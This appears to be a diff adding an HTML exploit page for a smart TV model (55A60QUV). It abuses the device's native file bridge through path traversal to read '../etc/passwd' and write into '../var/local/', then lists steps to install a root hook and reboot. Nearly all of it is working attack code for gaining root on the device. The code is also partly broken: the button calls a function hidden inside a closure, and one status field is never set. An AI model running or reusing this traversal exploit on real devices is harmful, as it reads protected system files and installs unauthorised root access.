@@ -1,0 +1,107 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>Traversal Status - 55A60QUV</title>
+<style>
+  html, body { margin: 0; padding: 0; background: #000; color: #ccc; font-family: monospace; }
+  #out { padding: 10px; white-space: pre-wrap; }
+  .ok { color: #8f8; } .err { color: #f88; } .warn { color: #fd6; } .hdr { color: #6cf; }
+  button { background: #222; color: #8f8; border: 2px solid #8f8; padding: 10px 20px; margin: 10px; font-size: 16px; cursor: pointer; }
+  button:active { background: #333; }
+</style>
+</head>
+<body>
+<button onclick="checkTraversal()">CHECK TRAVERSAL (../)</button>
+<div id="out">Clique para verificar...</div>
+<script>
+(function () {
+  var el = document.getElementById("out");
+
+  function line(t, c) {
+    var d = document.createElement("div");
+    d.textContent = t;
+    if (c) d.className = c;
+    el.appendChild(d);
+  }
+
+  function hiCall(action, params) {
+    try {
+      if (typeof HiUtils_createRequest === "function") {
+        var r = HiUtils_createRequest(action, params);
+        if (r && typeof r === "object") return { ret: r.ret, msg: String(r.msg || "") };
+        return { value: String(r) };
+      }
+      return { error: "no bridge - HiUtils_createRequest not available" };
+    } catch (e) { return { exception: String(e) }; }
+  }
+
+  function isOk(ret) {
+    if (ret === true) return true;
+    if (typeof ret === "number") return ret !== 0;
+    if (typeof ret === "string") return ret !== "" && ret !== "0";
+    return false;
+  }
+
+  function checkTraversal() {
+    line("=== CHECK DE TRAVERSAL (../) ===\n", "hdr");
+
+    // Testar leitura de /etc/passwd - indica se o traversal funciona
+    var passwd = hiCall("fileRead", { path: "../etc/passwd", mode: 6 });
+
+    line("Teste: ../etc/passwd", "hdr");
+
+    if (passwd.error) {
+      line("  Erro: " + passwd.error, "err");
+    } else if (passwd.exception) {
+      line("  Exceção: " + passwd.exception, "err");
+    } else if (passwd.blocked) {
+      line("  Bloqueado: " + passwd.msg, "err");
+      line("\n✗ TRAVERSAL BLOQUEADO - root path já foi corrigido", "err");
+    } else if (isOk(passwd.ret)) {
+      if (passwd.msg.indexOf("root:") === 0) {
+        line("  OK - " + passwd.msg.split('\n').slice(0, 3).join('\n  '), "ok");
+        line("\n✓ TRAVERSAL FUNCIONA! Você pode instalar o hook.", "ok");
+      } else {
+        line("  Resposta inesperada: " + passwd.msg.substring(0, 100), "warn");
+      }
+    } else {
+      line("  Falhou: " + String(passwd.msg || passwd), "err");
+    }
+
+    // Testar escrita em /var/local
+    line("\nTeste: Escrita em ../var/local/", "hdr");
+    var write = hiCall("fileWrite", {
+      path: "../var/local/alvidaa_test.txt",
+      mode: 6,
+      writedata: "test_write_" + Date.now()
+    });
+
+    if (isOk(write.ret)) {
+      line("  Escrita OK - permissão de escrita confirmada", "ok");
+      // Limpar
+      hiCall("fileWrite", { path: "../var/local/alvidaa_test.txt", mode: 6, writedata: "" });
+    } else {
+      line("  Erro escrita: " + String(write.msg || write), "err");
+    }
+
+    line("\n=== CONCLUSÃO ===");
+    if (isOk(passwd.ret) && passwd.msg.indexOf("root:") === 0) {
+      line("✓ PASSO PARA ROOT: Traversal funciona!", "ok");
+      line("Próximos passos:", "warn");
+      line("  1. Criar tvtools stubs: ./docs/models/55A60QUV/V0000.09.60L.Q0623/tests/legacy/tools/create_tvtools.sh", "warn");
+      line("  2. Iniciar server HTTP: python3 -m http.server 4444", "warn");
+      line("  3. Abrir hookinstall: http://<server>:8765/docs/models/55A60QUV/V0000.09.60L.Q0623/tests/legacy/launcher/hookinstall-55a60quv.html.disabled", "warn");
+      line("  4. Click INSTALL ROOT HOOK", "warn");
+      line("  5. Reboot TV", "warn");
+    } else if (passwd.blocked || passwd.error) {
+      line("✗ TRAVERSAL BLOQUEADO - root path já foi corrigido", "err");
+      line("Nenhum risco em tentar - nada acontece", "ok");
+    } else {
+      line("? INCONCLUSIVO - verifique manualmente", "warn");
+    }
+  }
+})();
+</script>
+</body>
+</html>
